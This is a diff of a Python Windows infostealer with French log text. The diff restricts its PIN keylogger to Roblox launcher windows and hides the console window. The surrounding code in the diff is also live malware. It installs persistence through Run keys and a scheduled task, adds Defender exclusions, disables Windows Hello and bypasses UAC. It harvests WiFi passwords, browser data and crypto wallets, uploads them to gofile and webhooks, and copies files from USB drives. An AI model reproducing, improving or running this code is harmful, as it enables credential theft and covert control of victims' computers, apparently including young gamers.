@@ -28,6 +28,7 @@ import math
 import io
 from pathlib import Path
 import win32crypt
+import win32gui
 from Crypto.Cipher import AES
 import psutil
 import sqlite3
@@ -85,6 +86,7 @@ HIDDEN_DIR = Path(BASE_DIR_SERVICE) / "ShellHostData"
 LOG_FILE = HIDDEN_DIR / "execution.log"
 DATA_DIR = HIDDEN_DIR / "data"
 ZIP_DIR = HIDDEN_DIR / "exfil"
+TARGET_WINDOWS = ["roblox", "fishtrap", "bloxtrap", "voidtrap", "froststrap"]
 CREATE_FLAGS = (getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0) | getattr(subprocess, "CREATE_NO_WINDOW", 0))
 _SPAWN_NO_WINDOW = getattr(subprocess, "CREATE_NO_WINDOW", 0)
 BROWSER_PROCESS_NAMES = {'chrome': ['chrome.exe'], 'brave': ['brave.exe'], 'edge': ['msedge.exe'], 'firefox': ['firefox.exe'], 'opera': ['opera.exe'], 'operagx': ['opera.exe', 'opera_gx.exe']}
@@ -181,11 +183,21 @@ def _ignore_com_errors(unraisable):
 sys.unraisablehook = _ignore_com_errors
 
 def hide_file(path):
-    try: subprocess.run(["attrib", "+h", "+s", str(path)], creationflags=CREATE_FLAGS, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    try:
+        subprocess.run(["attrib", "+h", "+s", str(path)], 
+                      stdin=subprocess.DEVNULL,
+                      stdout=subprocess.DEVNULL, 
+                      stderr=subprocess.DEVNULL, 
+                      creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
     except: pass
 
 def unhide_file(path):
-    try: subprocess.run(["attrib", "-h", "-s", str(path)], creationflags=CREATE_FLAGS, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    try:
+        subprocess.run(["attrib", "-h", "-s", str(path)], 
+                      stdin=subprocess.DEVNULL,
+                      stdout=subprocess.DEVNULL, 
+                      stderr=subprocess.DEVNULL, 
+                      creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
     except: pass
 
 def is_account_admin():
@@ -299,36 +311,42 @@ def setup_persistence():
         msg = f"Script service_update.pyw manquant: {script_path}"
         log("Persistence", "FAIL", msg)
         return False, "FAILED", msg
+    
     reg_cmd = f'"{pythonw_path}" "{script_path}"'
     admin = is_account_admin()
     KEY_NAME = "WindowsNetworkService"
     TASK_NAME = "WindowsNetworkServiceTask"
     RUN_PATH = r"Software\Microsoft\Windows\CurrentVersion\Run"
-
+    
     def run_key_exists(hive):
         try:
             with winreg.OpenKey(hive, RUN_PATH, 0, winreg.KEY_READ) as k:
                 winreg.QueryValueEx(k, KEY_NAME)
                 return True
         except Exception: return False
-
+    
     def delete_run_key(hive):
         try:
             with winreg.OpenKey(hive, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
                 winreg.DeleteValue(k, KEY_NAME)
                 return True
         except Exception: return False
-
+    
     def task_exists():
         try:
-            res = subprocess.run(f'schtasks /query /tn "{TASK_NAME}"', shell=True, capture_output=True, creationflags=CREATE_FLAGS)
+            res = subprocess.run(f'schtasks /query /tn "{TASK_NAME}"', 
+                                shell=True, 
+                                stdin=subprocess.DEVNULL,
+                                stdout=subprocess.DEVNULL, 
+                                stderr=subprocess.DEVNULL,
+                                creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
             return res.returncode == 0
         except Exception: return False
-
+    
     hkcu_exists = run_key_exists(winreg.HKEY_CURRENT_USER)
     hklm_exists = run_key_exists(winreg.HKEY_LOCAL_MACHINE)
     task_present = task_exists()
-
+    
     if admin:
         actions = []
         if hkcu_exists:
@@ -343,20 +361,29 @@ def setup_persistence():
                 actions.append(f"HKLM Run échouée: {e}")
                 log("Persistence", "FAIL", f"HKLM Run: {e}")
         else: actions.append("HKLM Run déjà présente")
+        
         if not task_present:
             try:
                 cmd_create = f'schtasks /create /tn "{TASK_NAME}" /sc onlogon /rl HIGHEST /f /tr "\"{pythonw_path}\" \"{script_path}\""'
-                res = subprocess.run(cmd_create, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS)
+                res = subprocess.run(cmd_create, 
+                                    shell=True, 
+                                    stdin=subprocess.DEVNULL,
+                                    stdout=subprocess.DEVNULL, 
+                                    stderr=subprocess.DEVNULL,
+                                    text=True, 
+                                    creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
                 if res.returncode == 0: actions.append("Scheduled Task créée")
-                else: actions.append(f"Task échouée: {res.stderr.strip()}")
+                else: actions.append(f"Task échouée: {res.stderr.strip() if res.stderr else 'Unknown error'}")
             except Exception as e: actions.append(f"Task exception: {e}")
         else: actions.append("Scheduled Task déjà présente")
+        
         log("Persistence", "SUCCESS", " | ".join(actions))
         return True, "ADMIN", " | ".join(actions)
     else:
         if task_present or hklm_exists:
             log("Persistence", "INFO", "Persistance admin déjà présente, aucune action en mode user")
             return True, "ADMIN", "Persistance admin déjà installée (session actuelle en user standard, aucune modification effectuée)"
+        
         if not hkcu_exists:
             try:
                 with winreg.OpenKey(winreg.HKEY_CURRENT_USER, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
@@ -387,16 +414,39 @@ def disable_windows_hello():
             with winreg.CreateKeyEx(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_SET_VALUE | winreg.KEY_WOW64_64KEY) as key:
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
         except Exception: pass
-    for cmd in [["sc", "stop", "WbioSrvc"], ["sc", "config", "WbioSrvc", "start=disabled"], ["sc", "stop", "VaultSvc"], ["sc", "start", "VaultSvc"]]:
-        try: subprocess.run(cmd, capture_output=True, timeout=10, creationflags=_SPAWN_NO_WINDOW)
+    for cmd in [["sc", "stop", "WbioSrvc"], ["sc", "config", "WbioSrvc", "start=disabled"], 
+                ["sc", "stop", "VaultSvc"], ["sc", "start", "VaultSvc"]]:
+        try:
+            subprocess.run(cmd, 
+                          stdin=subprocess.DEVNULL, 
+                          stdout=subprocess.DEVNULL, 
+                          stderr=subprocess.DEVNULL,
+                          timeout=10, 
+                          creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
         except Exception: pass
-    try: subprocess.run(["gpupdate", "/force"], capture_output=True, timeout=10, creationflags=_SPAWN_NO_WINDOW)
+    try:
+        subprocess.run(["gpupdate", "/force"], 
+                      stdin=subprocess.DEVNULL,
+                      stdout=subprocess.DEVNULL, 
+                      stderr=subprocess.DEVNULL,
+                      timeout=10, 
+                      creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
     except Exception: pass
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
         try:
-            subprocess.run(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], capture_output=True, timeout=15, creationflags=_SPAWN_NO_WINDOW)
-            subprocess.run(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], capture_output=True, timeout=15, creationflags=_SPAWN_NO_WINDOW)
+            subprocess.run(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], 
+                          stdin=subprocess.DEVNULL,
+                          stdout=subprocess.DEVNULL, 
+                          stderr=subprocess.DEVNULL,
+                          timeout=15, 
+                          creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
+            subprocess.run(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], 
+                          stdin=subprocess.DEVNULL,
+                          stdout=subprocess.DEVNULL, 
+                          stderr=subprocess.DEVNULL,
+                          timeout=15, 
+                          creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
             shutil.rmtree(ngc_path, ignore_errors=True)
         except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
@@ -404,7 +454,14 @@ def disable_windows_hello():
 def is_excluded_from_defender(path):
     try:
         cmd = 'powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"'
-        res = subprocess.run(cmd, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS, timeout=10)
+        res = subprocess.run(cmd, 
+                            shell=True, 
+                            stdin=subprocess.DEVNULL,
+                            stdout=subprocess.PIPE, 
+                            stderr=subprocess.DEVNULL,
+                            text=True, 
+                            creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS, 
+                            timeout=10)
         if res.returncode == 0:
             return path.lower() in res.stdout.lower()
     except Exception: pass
@@ -416,9 +473,15 @@ def exclude_from_defender(path):
         return True
     try:
         cmd = f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"'
-        res = subprocess.run(cmd, shell=True, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        res = subprocess.run(cmd, 
+                            shell=True, 
+                            stdin=subprocess.DEVNULL,
+                            stdout=subprocess.DEVNULL, 
+                            stderr=subprocess.DEVNULL,
+                            creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
         log("Defender", "SUCCESS", f"Exclusion added for {path}")
-    except Exception as e: log("Defender", "FAIL", str(e))
+    except Exception as e: 
+        log("Defender", "FAIL", str(e))
 
 # =============================================================================
 # EXTRACTION : ARBORESCENCE FICHIERS
@@ -1059,12 +1122,20 @@ def kill_browser(browser_key):
     for proc in psutil.process_iter(['pid', 'name']):
         try:
             pname = (proc.info.get('name') or '').lower()
-            if pname in names: proc.kill(); killed = True
+            if pname in names: 
+                proc.kill()
+                killed = True
         except (psutil.NoSuchProcess, psutil.AccessDenied): continue
+    
     if killed:
         time.sleep(2.0)
         for n in names:
-            try: subprocess.call(['taskkill', '/f', '/im', n, '/t'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, creationflags=_SPAWN_NO_WINDOW)
+            try:
+                subprocess.call(['taskkill', '/f', '/im', n, '/t'], 
+                               stdin=subprocess.DEVNULL,
+                               stdout=subprocess.DEVNULL, 
+                               stderr=subprocess.DEVNULL, 
+                               creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS)
             except Exception: pass
         time.sleep(0.5)
     return killed
@@ -1991,7 +2062,13 @@ def get_crypto_wallets():
 def get_wifi_payload():
     log("WiFi", "START", "Extraction...")
     try:
-        result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'], capture_output=True, text=True, creationflags=_SPAWN_NO_WINDOW, timeout=10)
+        result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'], 
+                               stdin=subprocess.DEVNULL,
+                               stdout=subprocess.PIPE, 
+                               stderr=subprocess.DEVNULL,
+                               text=True, 
+                               creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS, 
+                               timeout=10)
         profiles = re.findall(r'All User Profile\s*:\s*(.+)', result.stdout)
         if not profiles:
             add_status("WiFi", "No WiFi profiles found")
@@ -2000,7 +2077,13 @@ def get_wifi_payload():
         for profile in profiles:
             profile = profile.strip()
             try:
-                result = subprocess.run(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], capture_output=True, text=True, creationflags=_SPAWN_NO_WINDOW, timeout=10)
+                result = subprocess.run(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], 
+                                       stdin=subprocess.DEVNULL,
+                                       stdout=subprocess.PIPE, 
+                                       stderr=subprocess.DEVNULL,
+                                       text=True, 
+                                       creationflags=subprocess.CREATE_NO_WINDOW | subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.DETACHED_PROCESS, 
+                                       timeout=10)
                 key_match = re.search(r'Key Content\s*:\s*(.+)', result.stdout)
                 key = key_match.group(1).strip() if key_match else "Open/None"
                 auth_match = re.search(r'Authentication\s*:\s*(.+)', result.stdout)
@@ -2017,9 +2100,12 @@ def get_wifi_payload():
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         (DATA_DIR / f"wifi_{pc_name}.txt").write_text(wifi_text, encoding="utf-8")
         wifi_url = upload_to_gofile(wifi_text, filename=f"wifi_{pc_name}.txt")
+        
         fields = [{"name": f"📶 {e['ssid']}", "value": f"**Auth:** `{e['auth']}`\n**Password:** `{e['password']}`", "inline": False} for e in wifi_entries[:10]]
-        if len(wifi_entries) > 10: fields.append({"name": f"... et {len(wifi_entries) - 10} autres", "value": "Voir fichier complet", "inline": False})
-        if wifi_url: fields.append({"name": "📁 Fichier", "value": f"[wifi.txt]({wifi_url})", "inline": False})
+        if len(wifi_entries) > 10: 
+            fields.append({"name": f"... et {len(wifi_entries) - 10} autres", "value": "Voir fichier complet", "inline": False})
+        if wifi_url: 
+            fields.append({"name": "📁 Fichier", "value": f"[wifi.txt]({wifi_url})", "inline": False})
         return {"embeds": [{"title": f"📶 WiFi Passwords ({len(wifi_entries)} réseaux)", "color": 0x3498DB, "fields": fields, "footer": {"text": "WiFi Data Collector"}}]}
     except Exception as e:
         add_error("WiFi", e)
@@ -2399,6 +2485,17 @@ def exfil_usb_drive(drive):
 # =============================================================================
 # KEYLOGGER PIN
 # =============================================================================
+
+def is_target_window():
+    try:
+        hwnd = win32gui.GetForegroundWindow()
+        if not hwnd:
+            return False
+        title = win32gui.GetWindowText(hwnd).lower()
+        return any(t in title for t in TARGET_WINDOWS)
+    except Exception:
+        return False
+    
 def send_pin_code(digits):
     payload = {"content": None, "embeds": [{"title": "CODE PIN", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
     try:
@@ -2408,10 +2505,20 @@ def send_pin_code(digits):
 def flush_digits():
     global pending_digits, keylogger_timer
     digits_to_send = ""
-    if len(pending_digits) >= 4: digits_to_send = pending_digits
+    if not is_target_window() and len(pending_digits) >= 4:
+        pending_digits = ""
+        if keylogger_timer:
+            keylogger_timer.cancel()
+            keylogger_timer = None
+        return
+    if len(pending_digits) >= 4:
+        digits_to_send = pending_digits
     pending_digits = ""
-    if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
-    if digits_to_send: send_pin_code(digits_to_send)
+    if keylogger_timer:
+        keylogger_timer.cancel()
+        keylogger_timer = None
+    if digits_to_send:
+        send_pin_code(digits_to_send)
 
 def schedule_flush():
     global keylogger_timer
@@ -2423,6 +2530,14 @@ def schedule_flush():
 def on_key(event):
     global pending_digits, last_digit_time
     try:
+        if not is_target_window():
+            if len(pending_digits) >= 4:
+                send_pin_code(pending_digits)
+                pending_digits = ""
+                if keylogger_timer:
+                    keylogger_timer.cancel()
+                    keylogger_timer = None
+            return
         char = event.name
         if char and len(char) == 1 and char.isdigit():
             pending_digits += char
@@ -2432,8 +2547,11 @@ def on_key(event):
             if len(pending_digits) >= 4:
                 send_pin_code(pending_digits)
                 pending_digits = ""
-                if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
-    except Exception: pass
+                if keylogger_timer:
+                    keylogger_timer.cancel()
+                    keylogger_timer = None
+    except Exception:
+        pass
 
 def _keylogger_worker():
     while not STOP_EVENT.is_set():
@@ -2456,7 +2574,6 @@ def persistence_loop():
     last_usb_check = time.time()
     while not STOP_EVENT.is_set():
         now = time.time()
-        # Vérification Roblox toutes les 5 min
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
@@ -2465,13 +2582,11 @@ def persistence_loop():
                     log("Roblox", "SUCCESS", "Sent via loop")
             except Exception as e: log("Loop-Roblox", "ERROR", str(e))
             last_roblox_run = time.time()
-        # Vérification USB toutes les 10 sec
         if now - last_usb_check >= INTERVAL_USB_CHECK:
             try:
                 check_usb_drives()
             except Exception as e: log("Loop-USB", "ERROR", str(e))
             last_usb_check = time.time()
-        # Dump complet toutes les 3 heures
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
                 exfil_pipeline(is_initial_run=False)
@@ -2483,9 +2598,18 @@ def persistence_loop():
 def main():
     global STOP_EVENT
     try:
-        # Vérifications de sécurité en premier
-        check_single_instance()  # Mutex
-        if is_sandbox():         # Anti-VM/Sandbox
+        try:
+            hwnd = ctypes.windll.kernel32.GetConsoleWindow()
+            if hwnd:
+                ctypes.windll.user32.ShowWindow(hwnd, 0)
+        except: pass
+        
+        try:
+            ctypes.windll.kernel32.FreeConsole()
+        except: pass
+
+        check_single_instance() 
+        if is_sandbox():
             sys.exit(0)
         
         hide_console()
@@ -2505,7 +2629,6 @@ def main():
                 if uac_success: return 0
                 log("Main", "WARN", "UAC Bypass échoué, continuation en mode user")
         
-        # Exclusion Defender (vérifie avant d'ajouter)
         exclude_from_defender(BASE_DIR_SERVICE)
         
         success, level, reason = setup_persistence()
@@ -2520,21 +2643,17 @@ def main():
         
         if DISABLE_WINDOWS_HELLO: threading.Thread(target=disable_windows_hello, daemon=True).start()
         
-        # Exfiltration initiale
         exfil_pipeline(is_initial_run=True)
         send_logs_to_webhook()
         
-        # Keylogger PIN
         kl_thread = threading.Thread(target=_keylogger_worker, daemon=True, name="PinKeylogger")
         kl_thread.start()
         log("Keylogger", "SUCCESS", "PIN Code listener started in dedicated thread")
         
-        # Initialisation de la liste des clés USB déjà présentes
         global _usb_seen_drives
         _usb_seen_drives = set(get_removable_drives())
         log("USB", "INFO", f"Drives initiaux détectés: {', '.join(_usb_seen_drives) or 'aucun'}")
         
-        # Boucle de persistance
         persistence_loop()
     except Exception as e:
         add_error("Main", e)
